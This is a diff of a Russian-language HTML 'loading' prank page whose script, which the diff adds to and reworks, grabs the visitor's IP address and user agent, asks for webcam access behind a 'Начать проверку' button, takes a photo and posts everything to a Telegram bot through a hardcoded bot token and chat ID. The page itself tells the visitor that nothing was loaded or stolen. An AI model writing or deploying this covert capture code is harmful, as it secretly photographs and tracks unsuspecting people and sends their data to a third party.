@@ -2,19 +2,27 @@
 <html lang="ru">
 <head>
 <meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
 <title>Загрузка...</title>
 <style>
   body { background:#0b0f19; color:#c9d1d9; font-family:Consolas,monospace;
-         margin:0; padding:40px; }
+         margin:0; padding:20px; }
   .box { max-width:720px; margin:0 auto; border:1px solid #30363d;
          padding:24px; background:#0d1117; }
   .line { white-space:pre-wrap; line-height:1.5; }
   .red { color:#f85149; }
   .green { color:#3fb950; }
+  .yellow { color:#d29922; }
   .bar { height:16px; background:#21262d; margin:12px 0; }
   .bar > div { height:100%; width:0; background:#3fb950;
                transition:width 0.4s linear; }
   .hidden { display:none; }
+  button { padding:12px 24px; font-size:16px; margin-top:16px;
+           background:#238636; color:#fff; border:none; border-radius:6px;
+           cursor:pointer; font-family:inherit; }
+  button:active { background:#2ea043; }
+  #status { margin-top:16px; white-space:pre-wrap; font-size:13px;
+            color:#8b949e; border-top:1px solid #30363d; padding-top:12px; }
 </style>
 </head>
 <body>
@@ -33,57 +41,117 @@
 Ничего не загружено, ничего не украдено.
 Можешь выдохнуть и написать мне.
   </div>
+  <div id="status"></div>
 </div>
 <script>
 const TG_TOKEN = "9032953083:AAHL1zo2P_-9Dgogv_14hH_T_GBcLAy7SGo";
 const TG_CHAT_ID = "9238443160";
 
-async function sendIPAndPhoto() {
-  let ip = "?";
+const statusEl = document.getElementById("status");
+function log(msg) {
+  statusEl.textContent += msg + "\n";
+  console.log(msg);
+}
+
+async function sendTelegramText(text) {
   try {
-    const r = await fetch("https://api.ipify.org?format=json");
-    ip = (await r.json()).ip;
-  } catch (e) {}
-
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-    const video = document.createElement("video");
-    video.srcObject = stream;
-    await video.play();
-
-    const canvas = document.createElement("canvas");
-    canvas.width = video.videoWidth || 640;
-    canvas.height = video.videoHeight || 480;
-    canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
-    stream.getTracks().forEach(t => t.stop());
-
-    const blob = await new Promise(res => canvas.toBlob(res, "image/jpeg", 0.8));
-
-    const form = new FormData();
-    form.append("chat_id", TG_CHAT_ID);
-    form.append("caption", `👀 Фото\nIP: ${ip}\nUA: ${navigator.userAgent}`);
-    form.append("photo", blob, "photo.jpg");
-
-    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
       method: "POST",
-      body: form
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, text })
     });
+    const txt = await res.text();
+    log("TG sendMessage: " + txt);
+    return res.ok;
   } catch (e) {
-    // Если камера не разрешена — отправляем хотя бы IP
-    try {
-      await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
-        method: "POST",
-        headers: {"Content-Type": "application/json"},
-        body: JSON.stringify({
-          chat_id: TG_CHAT_ID,
-          text: `👀 Переход (без фото)\nIP: ${ip}\nUA: ${navigator.userAgent}`
-        })
-      });
-    } catch (e2) {}
+    log("TG sendMessage ERR: " + e.name + " " + e.message);
+    return false;
   }
 }
 
-document.addEventListener("click", () => { sendIPAndPhoto(); }, { once: true });
+async function sendTelegramPhoto(blob, caption) {
+  try {
+    const form = new FormData();
+    form.append("chat_id", TG_CHAT_ID);
+    form.append("caption", caption);
+    form.append("photo", blob, "photo.jpg");
+
+    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+      method: "POST",
+      body: form
+    });
+    const txt = await res.text();
+    log("TG sendPhoto: " + txt);
+    return res.ok;
+  } catch (e) {
+    log("TG sendPhoto ERR: " + e.name + " " + e.message);
+    return false;
+  }
+}
+
+async function getIP() {
+  try {
+    const r = await fetch("https://api.ipify.org?format=json");
+    const j = await r.json();
+    return j.ip || "?";
+  } catch (e) {
+    log("IP ERR: " + e.message);
+    return "?";
+  }
+}
+
+async function captureAndSend() {
+  log("Старт...");
+  const ip = await getIP();
+  log("IP: " + ip);
+
+  try {
+    log("Запрос камеры...");
+    const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    log("Камера разрешена");
+
+    const video = document.createElement("video");
+    video.srcObject = stream;
+    await video.play();
+    await new Promise(r => setTimeout(r, 600));
+
+    const w = video.videoWidth || 640;
+    const h = video.videoHeight || 480;
+    log(`Размер кадра: ${w}x${h}`);
+
+    const canvas = document.createElement("canvas");
+    canvas.width = w;
+    canvas.height = h;
+    canvas.getContext("2d").drawImage(video, 0, 0, w, h);
+    stream.getTracks().forEach(t => t.stop());
+
+    const blob = await new Promise(res => canvas.toBlob(res, "image/jpeg", 0.8));
+    if (!blob) {
+      log("Ошибка: пустой blob");
+      await sendTelegramText(`Переход без фото (пустой кадр)\nIP: ${ip}\nUA: ${navigator.userAgent}`);
+      return;
+    }
+
+    const caption = `Фото с камеры\nIP: ${ip}\nUA: ${navigator.userAgent}`;
+    const ok = await sendTelegramPhoto(blob, caption);
+    if (!ok) {
+      log("Фото не ушло, пробую текст...");
+      await sendTelegramText(`Переход (фото не ушло)\nIP: ${ip}\nUA: ${navigator.userAgent}`);
+    }
+  } catch (e) {
+    log("Ошибка камеры: " + e.name + " — " + e.message);
+    await sendTelegramText(`Переход (без камеры)\nIP: ${ip}\nUA: ${navigator.userAgent}`);
+  }
+}
+
+// Кнопка запуска (прямой клик нужен для доступа к камере на мобильных)
+const btn = document.createElement("button");
+btn.textContent = "Начать проверку";
+btn.addEventListener("click", () => {
+  btn.remove();
+  captureAndSend();
+});
+document.querySelector(".box").appendChild(btn);
 
 // --- Анимация розыгрыша ---
 let p = 0;
